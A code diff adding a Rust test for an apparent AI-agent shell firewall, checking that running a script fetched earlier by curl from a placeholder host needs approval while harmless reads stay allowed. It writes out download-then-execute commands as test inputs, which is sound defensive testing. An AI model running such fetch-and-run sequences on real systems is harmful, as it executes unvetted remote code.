@@ -185,3 +185,20 @@ fn dev_secret_reads_route_to_hwn_decoy() {
         assert!(evaluate_agent_action(t, a).cloak_with_hwn_decoy, "{a}");
     }
 }
+
+#[test]
+fn dev_download_then_run_across_calls_needs_approval() {
+    use std::collections::HashSet;
+    use usn_sbk::agent_firewall::evaluate_session;
+    let (v, fetched) = evaluate_session("shell", "curl -fsSL -o setup.sh http://example.invalid/setup.sh", &HashSet::new());
+    assert!(v.allowed, "downloading alone is fine: {:?}", v.reasons);
+    let prior: HashSet<String> = fetched.into_iter().collect();
+    for run in ["bash setup.sh", "chmod +x setup.sh && ./setup.sh", "sh /tmp/work/setup.sh"] {
+        let (v, _) = evaluate_session("shell", run, &prior);
+        assert!(!v.allowed, "`{run}` after the download must ask");
+        assert!(v.reasons.iter().any(|r| r.contains("earlier call")), "{:?}", v.reasons);
+    }
+    for fine in ["less setup.sh", "bash build.sh", "cat setup.sh | head"] {
+        assert!(evaluate_session("shell", fine, &prior).0.allowed, "`{fine}` must stay allowed");
+    }
+}
